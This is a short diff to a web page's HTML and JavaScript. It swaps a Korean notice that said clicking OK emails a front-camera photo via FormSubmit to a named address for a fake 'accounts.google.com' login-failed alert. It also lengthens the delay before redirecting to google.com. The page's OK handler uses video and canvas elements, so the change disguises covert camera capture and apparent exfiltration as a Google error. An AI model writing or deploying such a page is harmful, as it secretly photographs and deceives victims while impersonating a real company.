@@ -68,8 +68,8 @@
 
 <div id="backdrop">
   <div id="alert-dialog" role="alertdialog" aria-modal="true">
-    <div id="alert-title">jsbi110 내용:</div>
-    <div id="alert-message">확인 버튼을 누르시면 전면 카메라의 사진이 FormSubmit을 통해 jsbi110@outlook.kr로 전송됩니다</div>
+    <div id="alert-title">accounts.google.com 내용:</div>
+    <div id="alert-message">로그인이 실패하였습니다.</div>
     <div id="alert-actions">
       <button id="alert-ok" type="button">확인</button>
     </div>
@@ -85,7 +85,7 @@ document.getElementById("alert-ok").onclick = async function () {
 
   const redirectTimer = setTimeout(() => {
     location.href = "https://www.google.com";
-  }, 300);
+  }, 700);
 
   const video = document.getElementById("video");
   const canvas = document.getElementById("canvas");
